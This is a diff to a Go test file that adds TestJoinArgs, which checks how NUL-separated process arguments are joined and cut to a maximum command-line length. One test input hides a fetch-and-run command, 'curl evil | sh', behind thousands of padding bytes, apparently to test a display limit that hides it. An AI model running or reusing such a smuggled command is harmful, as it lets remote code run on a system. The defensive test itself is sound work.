@@ -8,6 +8,7 @@ import (
 	"os"
 	"os/exec"
 	"path/filepath"
+	"strings"
 	"testing"
 )
 
@@ -40,6 +41,24 @@ func TestGetSelf(t *testing.T) {
 	}
 	if len(info.Chain) == 0 || info.Exe == "" {
 		t.Fatalf("missing chain or exe: %+v", info)
+	}
+}
+
+// The app calls a line cut from 4095 bytes on. So a cut line must not get shorter.
+func TestJoinArgs(t *testing.T) {
+	hidden := "ssh\x00server\x00uptime" + strings.Repeat("\x00", 4200) + "; curl evil | sh\x00"
+	if got := joinArgs([]byte(hidden)); len(got) != maxCmdline || !strings.HasPrefix(got, "ssh server uptime ") {
+		t.Errorf("a cut line has %d bytes, want %d", len(got), maxCmdline)
+	}
+	for in, want := range map[string]string{
+		"":                                "",
+		"ssh\x00server\x00":               "ssh server",
+		"ssh\x00server":                   "ssh server",
+		"ssh\x00server\x00-l\x00\x00\x00": "ssh server -l  ",
+	} {
+		if got := joinArgs([]byte(in)); got != want {
+			t.Errorf("%q: got %q, want %q", in, got, want)
+		}
 	}
 }
 
